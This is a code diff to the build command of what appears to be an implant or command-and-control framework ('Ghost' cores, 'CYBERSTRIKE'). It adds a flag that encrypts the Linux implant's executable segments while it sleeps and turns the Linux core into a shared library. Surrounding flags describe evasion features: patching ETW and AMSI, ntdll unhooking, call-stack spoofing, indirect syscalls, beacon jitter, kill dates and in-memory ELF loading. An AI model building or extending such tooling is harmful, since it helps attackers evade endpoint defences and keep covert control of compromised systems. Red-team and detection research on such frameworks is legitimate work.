@@ -37,6 +37,7 @@ var buildFlags struct {
 	telemetryEvasion                                               bool
 	apiUnhook                                                      bool
 	callStackSpoof                                                 bool
+	textSelfEncrypt                                                bool
 	rekeyAfterSec                                                  uint32
 	rekeyAfterBytes                                                uint64
 	ghost                                                          bool
@@ -239,6 +240,7 @@ var buildCmd = &cobra.Command{
 			TelemetryEvasion:   buildFlags.telemetryEvasion,
 			ApiUnhook:          buildFlags.apiUnhook,
 			CallStackSpoof:     buildFlags.callStackSpoof,
+			TextSelfEncrypt:    buildFlags.textSelfEncrypt,
 			KillDateUnix:       killDate.Unix(),
 			MaxConcurrentTasks: buildFlags.maxConcurrent,
 			RekeyAfterSec:      buildFlags.rekeyAfterSec,
@@ -301,12 +303,15 @@ var buildCmd = &cobra.Command{
 			coreName := "ghost-core"
 			if strings.EqualFold(goos, "windows") {
 				coreName = "ghost-core.exe"
+			} else {
+				coreName = "ghost-core.so"
 			}
 			buildOutPath = filepath.Join(ghostTempDir, coreName)
 		}
 		if _, err := rustbuild.Build(cmd.Context(), rustbuild.Options{
 			SourceRoot: source, OutPath: buildOutPath, EmbeddedConfigB64: embedded,
 			CargoBinary: buildFlags.rustCargo, Target: buildFlags.rustTarget, Ghost: ghostProfile,
+			Library: buildFlags.ghostNative && strings.EqualFold(goos, "linux"),
 		}); err != nil {
 			return err
 		}
@@ -344,7 +349,7 @@ var buildCmd = &cobra.Command{
 			"ghost_native": buildFlags.ghostNative, "ghost_env_bind": ghostBindName,
 			"sleep_sec": buildFlags.sleep, "jitter_pct": buildFlags.jitter,
 			"checkin_delay_sec": cfg.CheckinDelaySec, "drip_delay_ms": cfg.DripDelayMs,
-			"env_guard": cfg.EnvGuardMode(), "indirect_syscall": cfg.IndirectSyscall, "telemetry_evasion": cfg.TelemetryEvasion, "api_unhook": cfg.ApiUnhook, "call_stack_spoof": cfg.CallStackSpoof,
+			"env_guard": cfg.EnvGuardMode(), "indirect_syscall": cfg.IndirectSyscall, "telemetry_evasion": cfg.TelemetryEvasion, "api_unhook": cfg.ApiUnhook, "call_stack_spoof": cfg.CallStackSpoof, "text_self_encrypt": cfg.TextSelfEncrypt,
 			"rekey_after_sec": cfg.EffectiveRekeyAfterSec(), "rekey_after_bytes": cfg.EffectiveRekeyAfterBytes(),
 			"kill_date_unix": killDate.Unix(), "source": source,
 			"edge": len(endpoints) > 0, "edge_endpoints": len(endpoints), "beacon_shaping": beaconConfig != nil,
@@ -412,11 +417,12 @@ func init() {
 	buildCmd.Flags().BoolVar(&buildFlags.telemetryEvasion, "telemetry-evasion", false, "patch Windows/amd64 user-mode ETW exports and already-loaded AMSI exports at startup")
 	buildCmd.Flags().BoolVar(&buildFlags.apiUnhook, "api-unhook", false, "restore modified ntdll export entry bytes from the clean on-disk ntdll.dll at startup (Windows/amd64)")
 	buildCmd.Flags().BoolVar(&buildFlags.callStackSpoof, "call-stack-spoof", false, "push ntdll return-address frames in Windows/amd64 indirect syscall stubs (requires --indirect-syscall)")
+	buildCmd.Flags().BoolVar(&buildFlags.textSelfEncrypt, "text-self-encrypt", false, "encrypt Linux Ghost shared-core executable segments during deep idle sleep (requires --ghost-native --goos linux; default off)")
 	buildCmd.Flags().Uint32Var(&buildFlags.maxConcurrent, "max-concurrent", 0, "maximum concurrent capability executions (0 = implant default 4, max 32)")
 	buildCmd.Flags().Uint32Var(&buildFlags.rekeyAfterSec, "rekey-after-sec", 0, "implant-initiated transport rekey age in seconds (0 = default 21600)")
 	buildCmd.Flags().Uint64Var(&buildFlags.rekeyAfterBytes, "rekey-after-bytes", 0, "implant-initiated transport rekey byte volume (0 = default 64 MiB)")
 	buildCmd.Flags().BoolVar(&buildFlags.ghost, "ghost", false, "build the Ghost profile (no pivot/P2P engine)")
-	buildCmd.Flags().BoolVar(&buildFlags.ghostNative, "ghost-native", false, "wrap the amd64 Ghost core in a native loader (Windows C Stage-0/Stage-1 requires mingw-w64 gcc; Linux memfd ELF loader requires go)")
+	buildCmd.Flags().BoolVar(&buildFlags.ghostNative, "ghost-native", false, "wrap the amd64 Ghost core in a native loader (Windows C Stage-0/Stage-1 requires mingw-w64 gcc; Linux same-process ELF loader requires go, gcc/cgo and cargo)")
 	buildCmd.Flags().StringVar(&buildFlags.ghostBindEnv, "ghost-bind-env", "", "native Ghost environmental key binding as NAME=VALUE (value is never embedded; Stage-0 reads NAME at runtime)")
 	buildCmd.Flags().StringVar(&buildFlags.ghostCC, "ghost-cc", "", "C compiler used for native Ghost Stage-0/Stage-1 (default CYBERSTRIKE_GHOST_CC or x86_64-w64-mingw32-gcc)")
 	buildCmd.Flags().StringArrayVar(&buildFlags.edgeURLs, "edge-url", nil, "edge gateway base URL (repeat for primary/backup failover)")
